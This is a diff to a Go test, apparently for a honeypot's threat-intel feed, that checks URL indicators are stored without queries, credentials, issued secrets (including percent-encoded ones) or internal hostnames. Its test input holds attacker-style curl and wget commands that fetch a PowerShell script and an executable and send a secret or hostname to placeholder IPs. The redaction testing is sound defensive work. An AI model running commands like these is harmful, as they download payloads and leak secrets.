@@ -131,15 +131,21 @@ func TestIOCShareDrops(t *testing.T) {
 }
 
 // A URL is recorded as its origin and as its path without user info, query and fragment, unless it
-// holds a secret issued to the session or names the world; the feed reports such a path.
+// holds a secret issued to the session (as written or percent-encoded) or names the world; the feed
+// reports such a path.
 func TestURLPathIOCs(t *testing.T) {
 	s, _ := intelServer(t)
 	a, _ := s.T.Resolve(nil, "ua:x|192.0.2.68")
 	secret := s.T.Issue(a, "ssh", "bwpadmin@bwp-db01")
 	w := s.P.world
 	host := strings.ToLower(w.Hosts[0].Hostname)
+	var enc strings.Builder // the secret with every byte percent-encoded
+	for i := range len(secret) {
+		fmt.Fprintf(&enc, "%%%02X", secret[i])
+	}
 	text := "curl -s 'http://203.0.113.80/ps/ball_b64.ps1?t=1#x' -o b.ps1; wget http://u:p@198.51.100.70:8080/file/agent.exe; " +
-		"curl http://www." + w.Domain + "/a/b; curl http://203.0.113.71/k/" + secret + "/x; curl http://203.0.113.72/up/" + host + "/d"
+		"curl http://www." + w.Domain + "/a/b; curl http://203.0.113.71/k/" + secret + "/x; curl http://203.0.113.72/up/" + host + "/d; " +
+		"curl http://203.0.113.73/k/" + enc.String() + "/x; curl http://203.0.113.74/k/" + strings.ReplaceAll(enc.String(), "%", "%25") + "/x"
 	s.textIntel(a, "web", "process", text, true)
 	c := s.T.IOC
 	c.mu.Lock()
@@ -156,7 +162,7 @@ func TestURLPathIOCs(t *testing.T) {
 		}
 	}
 	for _, v := range urls {
-		if strings.ContainsAny(v, "?#@") || strings.Contains(v, "/a/b") || strings.Contains(v, secret) || strings.Contains(v, host) {
+		if strings.ContainsAny(v, "?#@") || strings.Contains(v, "/a/b") || strings.Contains(v, "/k/") || strings.Contains(v, secret) || strings.Contains(v, host) {
 			t.Errorf("URL %s", v)
 		}
 	}
